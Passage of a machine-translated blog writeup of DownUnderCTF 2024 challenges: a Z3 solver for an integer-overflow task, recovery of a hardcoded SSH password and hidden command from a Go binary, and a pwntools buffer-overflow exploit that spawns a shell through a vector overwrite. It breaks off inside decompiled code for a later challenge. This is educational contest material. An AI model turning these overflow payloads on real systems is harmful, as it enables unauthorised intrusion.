@@ -1,0 +1,732 @@
+<!DOCTYPE html><html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width, initial-scale=1"><title>DUCTF 2024 Writeup | かえるのひみつきち</title><meta name="description" content="DUCTF 2024 Writeup"><link rel="canonical" href="https://kashiwaba-yuki.com/ctf-ductf-2024-en/"><meta name="giscus:backlink" content="https://kashiwaba-yuki.com/ctf-ductf-2024-en/"><link rel="icon" type="image/png" href="/icon.png"><link rel="apple-touch-icon" href="/icon.png"><link rel="alternate" type="application/rss+xml" title="かえるのひみつきち" href="/rss.xml"><meta property="og:title" content="DUCTF 2024 Writeup | かえるのひみつきち"><meta property="og:description" content="DUCTF 2024 Writeup"><meta property="og:site_name" content="かえるのひみつきち"><meta property="og:url" content="https://kashiwaba-yuki.com/ctf-ductf-2024-en/"><meta property="og:image" content="https://kashiwaba-yuki.com/media/cards/ctf-ductf-2024.png"><meta property="og:type" content="article"><script>
+      try {
+        if (localStorage.getItem('theme') === 'dark') document.documentElement.dataset.theme = 'dark';
+      } catch {}
+    </script><link rel="stylesheet" href="/_astro/_..DrhQLvix.css"><link rel="stylesheet" href="/_astro/Layout.GfBs9s8v.css"></head><body><a class="skip" href="#main">Skip to content</a><header class="site-header" id="top"><div class="wrap topbar"><a href="/" class="brand" aria-label="かえるのひみつきち"><img class="site-icon" src="/icon.png" width="50" height="50" alt=""></a><nav id="navigation" aria-label="Main"><a lang="en" href="/">Home</a><a lang="en" href="/tags/">Tags</a><a lang="en" href="/archive/">Archive</a><a lang="en" href="/about/">Profile</a></nav><div class="tools"><button class="search-opener" aria-label="Search articles" aria-haspopup="dialog"><svg xmlns="http://www.w3.org/2000/svg" width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-search" aria-hidden="true"><path d="m21 21-4.34-4.34"></path><circle cx="11" cy="11" r="8"></circle></svg><span>Search articles</span><kbd>/</kbd></button><a class="language" href="/"><svg xmlns="http://www.w3.org/2000/svg" width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-globe" aria-hidden="true"><circle cx="12" cy="12" r="10"></circle><path d="M12 2a14.5 14.5 0 0 0 0 20 14.5 14.5 0 0 0 0-20"></path><path d="M2 12h20"></path></svg>日本語</a><button class="icon-button theme" aria-label="Dark mode"><svg xmlns="http://www.w3.org/2000/svg" width="21" height="21" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-moon moon" aria-hidden="true"><path d="M20.985 12.486a9 9 0 1 1-9.473-9.472c.405-.022.617.46.402.803a6 6 0 0 0 8.268 8.268c.344-.215.825-.004.803.401"></path></svg><svg xmlns="http://www.w3.org/2000/svg" width="21" height="21" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-sun sun" aria-hidden="true"><circle cx="12" cy="12" r="4"></circle><path d="M12 2v2"></path><path d="M12 20v2"></path><path d="m4.93 4.93 1.41 1.41"></path><path d="m17.66 17.66 1.41 1.41"></path><path d="M2 12h2"></path><path d="M20 12h2"></path><path d="m6.34 17.66-1.41 1.41"></path><path d="m19.07 4.93-1.41 1.41"></path></svg></button><button class="icon-button nav-toggle" aria-label="Menu" aria-expanded="false" aria-controls="navigation"><svg xmlns="http://www.w3.org/2000/svg" width="23" height="23" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-menu" aria-hidden="true"><path d="M4 5h16"></path><path d="M4 12h16"></path><path d="M4 19h16"></path></svg></button></div></div></header><main id="main"><article class="reading"><a class="back" href="/tag/english/"><svg xmlns="http://www.w3.org/2000/svg" width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-arrow-left" aria-hidden="true"><path d="m12 19-7-7 7-7"></path><path d="M19 12H5"></path></svg> All articles</a><header><h1>DUCTF 2024 Writeup</h1><time datetime="2024-07-12T00:00:00.000Z"><svg xmlns="http://www.w3.org/2000/svg" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-calendar-days" aria-hidden="true"><path d="M8 2v3"></path><path d="M16 2v3"></path><rect x="3" y="3" width="18" height="18" rx="2"></rect><path d="M3 9h18"></path><path d="M8 13h.01"></path><path d="M12 13h.01"></path><path d="M16 13h.01"></path><path d="M8 17h.01"></path><path d="M12 17h.01"></path><path d="M16 17h.01"></path></svg> 2024.07.12</time><div class="chips"><a href="/tag/rev-en/">Rev (en)</a><a href="/tag/pwn-en/">Pwn (en)</a><a href="/tag/forensic-en/">Forensic (en)</a><a href="/tag/english/">English</a></div></header><details class="toc" open><summary>Contents</summary><a href="#table-of-contents">Table of Contents</a><a href="#number-mashingrev">number mashing(Rev)</a><a href="#sssshhhhrev">sssshhhh(Rev)</a><a class="nested" href="#identifying-the-password-checking-code">Identifying the password-checking code</a><a class="nested" href="#investigating-what-happens-after-login">Investigating what happens after login</a><a href="#vector-overflowpwn">vector overflow(Pwn)</a><a href="#yawapwn">yawa(Pwn)</a><a href="#babys-first-forensicsforensic">Baby&#39;s First Forensics(Forensic)</a><a href="#sam-i-amforensic">SAM I AM(Forensic)</a><a href="#bad-policiesforensic">Bad Policies(Forensic)</a><a href="#emuc2forensic">emuc2(Forensic)</a><a href="#macro-magicforensic">Macro Magic(Forensic)</a><a href="#lost-in-memoryforensic">Lost in Memory(Forensic)</a><a class="nested" href="#task-1">Task 1</a><a class="nested" href="#task-2">Task 2</a><a class="nested" href="#task-3">Task 3</a><a class="nested" href="#task-4">Task 4</a><a href="#summary">Summary</a></details><div class="prose"><blockquote>
+<p>This page has been machine-translated from the <a href="/ctf-ductf-2024">original page</a>.</p>
+</blockquote>
+<p>This is a writeup for DUCTF.</p>
+<p>I'm very grateful that DUCTF publishes proper official writeups.</p>
+<p>Reference: <a href="https://github.com/DownUnderCTF/Challenges_2024_Public/tree/main">DownUnderCTF/Challenges_2024_Public: Files + Solutions for DownUnderCTF 2024 Challenges</a></p>
+<!-- omit in toc -->
+<h2 id="table-of-contents">Table of Contents</h2>
+<ul>
+<li><a href="#number-mashingrev">number mashing(Rev)</a></li>
+<li><a href="#sssshhhhrev">sssshhhh(Rev)</a>
+<ul>
+<li><a href="#identifying-the-password-checking-code">Identifying the password-checking code</a></li>
+<li><a href="#investigating-what-happens-after-login">Investigating what happens after login</a></li>
+</ul>
+</li>
+<li><a href="#vector-overflowpwn">vector overflow(Pwn)</a></li>
+<li><a href="#yawapwn">yawa(Pwn)</a></li>
+<li><a href="#babys-first-forensicsforensic">Baby's First Forensics(Forensic)</a></li>
+<li><a href="#sam-i-amforensic">SAM I AM(Forensic)</a></li>
+<li><a href="#bad-policiesforensic">Bad Policies(Forensic)</a></li>
+<li><a href="#emuc2forensic">emuc2(Forensic)</a></li>
+<li><a href="#macro-magicforensic">Macro Magic(Forensic)</a></li>
+<li><a href="#lost-in-memoryforensic">Lost in Memory(Forensic)</a>
+<ul>
+<li><a href="#task-1">Task 1</a></li>
+<li><a href="#task-2">Task 2</a></li>
+<li><a href="#task-3">Task 3</a></li>
+<li><a href="#task-4">Task 4</a></li>
+</ul>
+</li>
+<li><a href="#summary">Summary</a></li>
+</ul>
+<h2 id="number-mashingrev">number mashing(Rev)</h2>
+<blockquote>
+<p>Mash your keyboard numpad in a specific order and a flag might just pop out!</p>
+</blockquote>
+<p>When I decompiled the challenge binary, I found that it executes the following code.</p>
+<pre class="astro-code" data-language="c" tabindex="0"><code class="language-c"><span style="color:var(--astro-code-token-function)">printf</span>(<span style="color:var(--astro-code-token-string-expression)">"Give me some numbers: "</span>);
+<span style="color:var(--astro-code-token-function)">__isoc99_scanf</span>(<span style="color:var(--astro-code-token-string-expression)">"</span><span style="color:var(--astro-code-token-constant)">%d</span><span style="color:var(--astro-code-token-string-expression)"> </span><span style="color:var(--astro-code-token-constant)">%d</span><span style="color:var(--astro-code-token-string-expression)">"</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-keyword)">&amp;</span>A<span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-keyword)">&amp;</span>B);
+<span style="color:var(--astro-code-token-keyword)">if</span> (((A <span style="color:var(--astro-code-token-keyword)">==</span> <span style="color:var(--astro-code-token-constant)">0</span>) <span style="color:var(--astro-code-token-keyword)">||</span> (B <span style="color:var(--astro-code-token-keyword)">==</span> <span style="color:var(--astro-code-token-constant)">0</span>)) <span style="color:var(--astro-code-token-keyword)">||</span> (B <span style="color:var(--astro-code-token-keyword)">==</span> <span style="color:var(--astro-code-token-constant)">1</span>)) {
+    <span style="color:var(--astro-code-token-function)">puts(</span><span style="color:var(--astro-code-token-string-expression)">"Nope!"</span><span style="color:var(--astro-code-token-function)">)</span>;
+    <span style="color:var(--astro-code-token-function)">exit(</span><span style="color:var(--astro-code-token-constant)">1</span><span style="color:var(--astro-code-token-function)">)</span>;
+}
+x <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-constant)">0</span>;
+<span style="color:var(--astro-code-token-keyword)">if</span> (B <span style="color:var(--astro-code-token-keyword)">!=</span> <span style="color:var(--astro-code-token-constant)">0</span>) {
+    x <span style="color:var(--astro-code-token-keyword)">=</span> A <span style="color:var(--astro-code-token-keyword)">/</span> B;
+}
+<span style="color:var(--astro-code-token-keyword)">if</span> (x <span style="color:var(--astro-code-token-keyword)">!=</span> A) {
+    <span style="color:var(--astro-code-token-function)">puts(</span><span style="color:var(--astro-code-token-string-expression)">"Nope!"</span><span style="color:var(--astro-code-token-function)">)</span>;
+    <span style="color:var(--astro-code-token-function)">exit(</span><span style="color:var(--astro-code-token-constant)">1</span><span style="color:var(--astro-code-token-function)">)</span>;
+}
+</code></pre>
+<p>It seems you can get the flag by supplying input where the result x of <code>x = A / B</code> becomes equal to A, using a non-zero <code>int</code> A and an <code>int</code> B that is neither 0 nor 1.</p>
+<p>I immediately realized that this probably involved taking advantage of integer overflow, but I couldn't make such values by hand.</p>
+<p>After wasting a bunch of time, I finally realized I could just solve it with Z3, wrote the following solver, and got the flag in three minutes.</p>
+<pre class="astro-code" data-language="python" tabindex="0"><code class="language-python"><span style="color:var(--astro-code-token-keyword)">from</span> z3 <span style="color:var(--astro-code-token-keyword)">import</span> <span style="color:var(--astro-code-token-keyword)">*</span>
+A <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">BitVec</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">"A"</span><span style="color:var(--astro-code-token-punctuation)">, </span><span style="color:var(--astro-code-token-constant)">32</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+B <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">BitVec</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">"B"</span><span style="color:var(--astro-code-token-punctuation)">, </span><span style="color:var(--astro-code-token-constant)">32</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+s <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">Solver</span><span style="color:var(--astro-code-token-punctuation)">()</span>
+s<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">add</span><span style="color:var(--astro-code-token-punctuation)">(A </span><span style="color:var(--astro-code-token-keyword)">!=</span><span style="color:var(--astro-code-token-punctuation)"> </span><span style="color:var(--astro-code-token-constant)">0</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+s<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">add</span><span style="color:var(--astro-code-token-punctuation)">(B </span><span style="color:var(--astro-code-token-keyword)">!=</span><span style="color:var(--astro-code-token-punctuation)"> </span><span style="color:var(--astro-code-token-constant)">0</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+s<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">add</span><span style="color:var(--astro-code-token-punctuation)">(B </span><span style="color:var(--astro-code-token-keyword)">!=</span><span style="color:var(--astro-code-token-punctuation)"> </span><span style="color:var(--astro-code-token-constant)">1</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+s<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">add</span><span style="color:var(--astro-code-token-punctuation)">(A </span><span style="color:var(--astro-code-token-keyword)">==</span><span style="color:var(--astro-code-token-punctuation)"> (A</span><span style="color:var(--astro-code-token-keyword)">/</span><span style="color:var(--astro-code-token-punctuation)">B))</span>
+
+s<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">check</span><span style="color:var(--astro-code-token-punctuation)">()</span>
+s<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">model</span><span style="color:var(--astro-code-token-punctuation)">()</span>
+<span style="color:var(--astro-code-token-comment)"># [B = 4294967295, A = 2147483648]</span>
+</code></pre>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240706120230451.png" alt="image-20240706120230451"></p>
+<h2 id="sssshhhhrev">sssshhhh(Rev)</h2>
+<blockquote>
+<p>Great news! We found the Kookaburras!... Bad news.. They're locked up. We've managed to get access to the central terminal and ripped a binary off of it for you to analyse. Maybe you can find a way to free our friends?</p>
+</blockquote>
+<p>When I decompiled the challenge binary, it appeared to be a Go binary using a library called Wish.</p>
+<p>Wish is a library for creating applications that can be accessed remotely over SSH.</p>
+<p>Reference: <a href="https://github.com/charmbracelet/wish">charmbracelet/wish: Make SSH apps, just like that! 💫</a></p>
+<p>When I actually connected to the challenge binary, it asked for a password for SSH access.</p>
+<p>The password requested there seemed to be different from an actual Linux user's password, so I assumed it was likely defined inside the program.</p>
+<p>So I decided to search the decompiled output for code that registers or verifies the password.</p>
+<h3 id="identifying-the-password-checking-code">Identifying the password-checking code</h3>
+<p>Eventually, after searching the Ghidra symbol tree for the string <code>password</code>, I found that a variable with the symbol name <code>password_spill</code> exists in the <code>RunSSH</code> code inside the <code>main</code> function.</p>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240709235202473.png" alt="image-20240709235202473"></p>
+<p>The decompiled output of this function was as follows.</p>
+<p>The check <code>param_1 == 0x23</code> looked suspicious, as if it might be validating the password string.</p>
+<pre class="astro-code" data-language="c" tabindex="0"><code class="language-c">undefined8 main.RunSSH.<span style="color:var(--astro-code-token-function)">func2</span>(<span style="color:var(--astro-code-token-keyword)">long</span> param_1)
+{
+  undefined8 uVar1;
+  <span style="color:var(--astro-code-token-keyword)">long</span> unaff_R14;
+  <span style="color:var(--astro-code-token-constant)">github</span><span style="color:var(--astro-code-token-punctuation)">.</span>com<span style="color:var(--astro-code-token-keyword)">/</span>charmbracelet<span style="color:var(--astro-code-token-keyword)">/</span><span style="color:var(--astro-code-token-constant)">ssh</span><span style="color:var(--astro-code-token-punctuation)">.</span>Context ctx_spill;
+  string password_spill;
+  
+  <span style="color:var(--astro-code-token-keyword)">while</span> (<span style="color:var(--astro-code-token-keyword)">&amp;</span>stack0x00000000 <span style="color:var(--astro-code-token-keyword)">&lt;=</span> <span style="color:var(--astro-code-token-keyword)">*</span>(undefined <span style="color:var(--astro-code-token-keyword)">**</span>)(unaff_R14 <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">10</span>)) {
+    <span style="color:var(--astro-code-token-constant)">runtime</span><span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">morestack_noctxt</span>();
+  }
+  <span style="color:var(--astro-code-token-keyword)">if</span> (param_1 <span style="color:var(--astro-code-token-keyword)">==</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">23</span>) {
+    uVar1 <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-constant)">runtime</span><span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">memequal</span>();
+  }
+  <span style="color:var(--astro-code-token-keyword)">else</span> {
+    uVar1 <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-constant)">0</span>;
+  }
+  <span style="color:var(--astro-code-token-keyword)">return</span> uVar1;
+}
+</code></pre>
+<p>Although it is not shown in this decompilation result because Ghidra apparently could not analyze the binary properly, the disassembly shows that a hardcoded string is passed as an argument to the <code>memequal</code> function, as shown below.</p>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240709235520768.png" alt="image-20240709235520768"></p>
+<p>For this function, Binary Ninja produced a more accurate decompilation.</p>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240710000737657.png" alt="image-20240710000737657"></p>
+<p>The <code>memequal</code> called here seems to compare whether the argument values match.</p>
+<p>I actually tried entering the hardcoded string <code>ManIReallyHateThoseDamnKookaburras!</code> as the password, and the check succeeded, confirming that this was indeed where the password was being verified.</p>
+<p>However, even though the password check passed, the text <code>No valid command</code> was displayed and the connection was closed, so I still couldn't determine the flag.</p>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240710001206256.png" alt="image-20240710001206256"></p>
+<p>From here, it looked like I needed to identify some way this program returns the flag.</p>
+<h3 id="investigating-what-happens-after-login">Investigating what happens after login</h3>
+<p>When I log in to this app over SSH, after <code>Welcome &lt;USER&gt;</code> it shows the following line: <code>This is the Kookaburra holding cells. Contained: 11912 Kookaburras         -&gt; No valid command</code>.</p>
+<p>From this, I could tell that I would probably get the flag by executing some valid command over SSH.</p>
+<p>It appears that the Wish library handles SSH commands with a function called <code>Command</code>.</p>
+<p>Reference: <a href="https://github.com/charmbracelet/wish/blob/4f1d502c6a084e95b0065dbacdba94fbc295c992/cmd.go#L27">wish/cmd.go at 4f1d502c6a084e95b0065dbacdba94fbc295c992 · charmbracelet/wish</a></p>
+<p>As a quick test, I searched the symbol tree for the text <code>Command</code>, and found the function <code>github.com/charmbracelet/ssh.(*session).Command</code>.</p>
+<p>That looked like the function handling commands received over SSH.</p>
+<p>When I set a breakpoint there and ran it, I confirmed that it really does process the received command inside this function.</p>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240710214046961.png" alt="image-20240710214046961"></p>
+<p>Stepping through with gdb showed that this function passes the received command to <code>main.RunSSH.MiddlewareWithLogger.func8.1</code>, and during the processing of that function, <code>No valid command</code> was printed.</p>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240710214133949.png" alt="image-20240710214133949"></p>
+<p>Reading through the code of <code>main.RunSSH.MiddlewareWithLogger.func8.1</code> carefully, I found the following branch where the input value is compared against the text <code>UnlockTheCells</code>.</p>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240710220108173.png" alt="image-20240710220108173"></p>
+<p>So I opened an SSH connection that executed this command, and I was able to obtain the correct flag.</p>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240710220403373.png" alt="image-20240710220403373"></p>
+<p>Analyzing Go binaries was difficult.</p>
+<h2 id="vector-overflowpwn">vector overflow(Pwn)</h2>
+<blockquote>
+<p>vector overflow</p>
+</blockquote>
+<p>The challenge provides the binary and the following source code.</p>
+<p>In this binary, the global variables <code>buf</code> and <code>vector v</code> are defined.</p>
+<pre class="astro-code" data-language="c" tabindex="0"><code class="language-c"><span style="color:var(--astro-code-token-keyword)">#include</span> <span style="color:var(--astro-code-token-string-expression)">&lt;cstdlib&gt;</span>
+<span style="color:var(--astro-code-token-keyword)">#include</span> <span style="color:var(--astro-code-token-string-expression)">&lt;iostream&gt;</span>
+<span style="color:var(--astro-code-token-keyword)">#include</span> <span style="color:var(--astro-code-token-string-expression)">&lt;string&gt;</span>
+<span style="color:var(--astro-code-token-keyword)">#include</span> <span style="color:var(--astro-code-token-string-expression)">&lt;vector&gt;</span>
+
+<span style="color:var(--astro-code-token-keyword)">char</span> buf[<span style="color:var(--astro-code-token-constant)">16</span>];
+std::vector<span style="color:var(--astro-code-token-keyword)">&lt;char&gt;</span> v <span style="color:var(--astro-code-token-keyword)">=</span> {<span style="color:var(--astro-code-token-string-expression)">'X'</span><span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-string-expression)">'X'</span><span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-string-expression)">'X'</span><span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-string-expression)">'X'</span><span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-string-expression)">'X'</span>};
+
+<span style="color:var(--astro-code-token-keyword)">void</span> <span style="color:var(--astro-code-token-function)">lose</span>() {
+    <span style="color:var(--astro-code-token-function)">puts(</span><span style="color:var(--astro-code-token-string-expression)">"Bye!"</span><span style="color:var(--astro-code-token-function)">)</span>;
+    <span style="color:var(--astro-code-token-function)">exit(</span><span style="color:var(--astro-code-token-constant)">1</span><span style="color:var(--astro-code-token-function)">)</span>;
+}
+
+<span style="color:var(--astro-code-token-keyword)">void</span> <span style="color:var(--astro-code-token-function)">win</span>() {
+    <span style="color:var(--astro-code-token-function)">system(</span><span style="color:var(--astro-code-token-string-expression)">"/bin/sh"</span><span style="color:var(--astro-code-token-function)">)</span>;
+    <span style="color:var(--astro-code-token-function)">exit(</span><span style="color:var(--astro-code-token-constant)">0</span><span style="color:var(--astro-code-token-function)">)</span>;
+}
+
+<span style="color:var(--astro-code-token-keyword)">int</span> <span style="color:var(--astro-code-token-function)">main</span>() {
+    <span style="color:var(--astro-code-token-keyword)">char</span> ductf[<span style="color:var(--astro-code-token-constant)">6</span>] <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"DUCTF"</span>;
+    <span style="color:var(--astro-code-token-keyword)">char*</span> d <span style="color:var(--astro-code-token-keyword)">=</span> ductf;
+
+    std::cin <span style="color:var(--astro-code-token-keyword)">&gt;&gt;</span> buf;
+    <span style="color:var(--astro-code-token-keyword)">if</span>(<span style="color:var(--astro-code-token-constant)">v</span><span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">size</span>() <span style="color:var(--astro-code-token-keyword)">==</span> <span style="color:var(--astro-code-token-constant)">5</span>) {
+        <span style="color:var(--astro-code-token-keyword)">for</span>(auto <span style="color:var(--astro-code-token-keyword)">&amp;</span>c : v) {
+            <span style="color:var(--astro-code-token-keyword)">if</span>(c <span style="color:var(--astro-code-token-keyword)">!=</span> <span style="color:var(--astro-code-token-keyword)">*</span>d<span style="color:var(--astro-code-token-keyword)">++</span>) {
+                <span style="color:var(--astro-code-token-function)">lose()</span>;
+            }
+        }
+
+        <span style="color:var(--astro-code-token-function)">win()</span>;
+    }
+
+    <span style="color:var(--astro-code-token-function)">lose()</span>;
+}
+</code></pre>
+<p>There is of course an obvious vulnerability in <code>buf</code>, which receives the input, but the code starting from <code>if(v.size() == 5)</code> treats it as a vector object rather than plain text, so if you want to tamper with the value via a buffer overflow, you need to craft the input carefully.</p>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240706153224836.png" alt="image-20240706153224836"></p>
+<p>The vector object stores a pointer to its buffer at the beginning, and its size seems to be calculated from the difference to the next address.</p>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240706153305405.png" alt="image-20240706153305405"></p>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240706153325903.png" alt="image-20240706153325903"></p>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240706153424460.png" alt="image-20240706153424460"></p>
+<p>So I used a buffer overflow to place, into the vector, a pointer to an address containing the string <code>DUCTF</code>, and then placed the address 5 bytes past that as the next address, thereby overriding the vector.</p>
+<p>You can get the flag by running the following solver.</p>
+<pre class="astro-code" data-language="c" tabindex="0"><code class="language-c">from pwn import <span style="color:var(--astro-code-token-keyword)">*</span>
+
+# Set context
+context.arch <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"amd64"</span>
+context.endian <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"little"</span>
+context.word_size <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-constant)">64</span>
+
+# Set target
+TARGET_PATH <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"./vector_overflow"</span>
+exe <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">ELF</span>(TARGET_PATH)
+
+target <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">remote</span>(<span style="color:var(--astro-code-token-string-expression)">"2024.ductf.dev"</span><span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-constant)">30013</span>)
+
+# Exploit
+payload <span style="color:var(--astro-code-token-keyword)">=</span> b<span style="color:var(--astro-code-token-string-expression)">"DUCTF\x00"</span> <span style="color:var(--astro-code-token-keyword)">+</span> b<span style="color:var(--astro-code-token-string-expression)">"A"</span><span style="color:var(--astro-code-token-keyword)">*</span>(<span style="color:var(--astro-code-token-constant)">16</span><span style="color:var(--astro-code-token-keyword)">-</span><span style="color:var(--astro-code-token-constant)">6</span>) <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-function)">p64</span>(<span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">4051e0</span>) <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-function)">p64</span>(<span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">4051e0</span><span style="color:var(--astro-code-token-keyword)">+</span><span style="color:var(--astro-code-token-constant)">5</span>)
+target.<span style="color:var(--astro-code-token-function)">sendline</span>(payload)
+
+# Finish exploit
+target.<span style="color:var(--astro-code-token-function)">interactive</span>()
+target.<span style="color:var(--astro-code-token-function)">clean</span>()
+</code></pre>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240706153124754.png" alt="image-20240706153124754"></p>
+<h2 id="yawapwn">yawa(Pwn)</h2>
+<blockquote>
+<p>Yet another welcome application.</p>
+</blockquote>
+<p>The challenge provides an ELF file and a library file.</p>
+<p>When I decompiled the binary, I got the following code.</p>
+<pre class="astro-code" data-language="c" tabindex="0"><code class="language-c">undefined4 <span style="color:var(--astro-code-token-function)">menu</span>(<span style="color:var(--astro-code-token-keyword)">void</span>)
+{
+  <span style="color:var(--astro-code-token-keyword)">long</span> in_FS_OFFSET;
+  undefined4 local_14;
+  <span style="color:var(--astro-code-token-keyword)">long</span> local_10;
+  
+  local_10 <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-keyword)">*</span>(<span style="color:var(--astro-code-token-keyword)">long</span> <span style="color:var(--astro-code-token-keyword)">*</span>)(in_FS_OFFSET <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">28</span>);
+  <span style="color:var(--astro-code-token-function)">puts(</span><span style="color:var(--astro-code-token-string-expression)">"1. Tell me your name"</span><span style="color:var(--astro-code-token-function)">)</span>;
+  <span style="color:var(--astro-code-token-function)">puts(</span><span style="color:var(--astro-code-token-string-expression)">"2. Get a personalised greeting"</span><span style="color:var(--astro-code-token-function)">)</span>;
+  <span style="color:var(--astro-code-token-function)">printf(</span><span style="color:var(--astro-code-token-string-expression)">"&gt; "</span><span style="color:var(--astro-code-token-function)">)</span>;
+  <span style="color:var(--astro-code-token-function)">__isoc99_scanf(</span><span style="color:var(--astro-code-token-keyword)">&amp;</span><span style="color:var(--astro-code-token-function)">DAT_00102042</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-keyword)">&amp;</span><span style="color:var(--astro-code-token-function)">local_14)</span>;
+  <span style="color:var(--astro-code-token-keyword)">if</span> (local_10 <span style="color:var(--astro-code-token-keyword)">!=</span> <span style="color:var(--astro-code-token-keyword)">*</span>(<span style="color:var(--astro-code-token-keyword)">long</span> <span style="color:var(--astro-code-token-keyword)">*</span>)(in_FS_OFFSET <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">28</span>)) {
+<span style="color:var(--astro-code-token-comment)">                    /* WARNING: Subroutine does not return */</span>
+    <span style="color:var(--astro-code-token-function)">__stack_chk_fail()</span>;
+  }
+  <span style="color:var(--astro-code-token-keyword)">return</span> local_14;
+}
+
+undefined8 <span style="color:var(--astro-code-token-function)">main</span>(EVP_PKEY_CTX <span style="color:var(--astro-code-token-keyword)">*</span>param_1)
+{
+  <span style="color:var(--astro-code-token-keyword)">int</span> iVar1;
+  <span style="color:var(--astro-code-token-keyword)">long</span> in_FS_OFFSET;
+  undefined name [<span style="color:var(--astro-code-token-constant)">88</span>];
+  <span style="color:var(--astro-code-token-keyword)">long</span> local_10;
+  
+  local_10 <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-keyword)">*</span>(<span style="color:var(--astro-code-token-keyword)">long</span> <span style="color:var(--astro-code-token-keyword)">*</span>)(in_FS_OFFSET <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">28</span>);
